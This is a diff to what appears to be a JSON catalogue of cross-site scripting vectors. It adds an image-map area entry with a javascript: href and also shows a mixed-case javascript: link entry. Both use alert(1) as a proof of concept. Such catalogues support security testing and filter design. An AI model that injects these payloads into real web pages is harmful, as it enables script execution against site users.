@@ -10,6 +10,11 @@
     "browsers": ["chrome", "firefox", "safari"]
   },
   {
+    "description": "Image map area JavaScript protocol",
+    "code": "<img src=\"data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' width='200' height='300' style='background:blue'/>\" usemap=\"#x\"><map name=\"x\"><area shape=\"default\" href=\"javascript:alert(1)\"></map>",
+    "browsers": ["chrome", "firefox", "safari"]
+  },
+  {
     "description": "The protocol is not case sensitive",
     "code": "<a href=\"JaVaScript:alert(1)\">XSS</a>",
     "browsers": ["chrome", "firefox", "safari"]
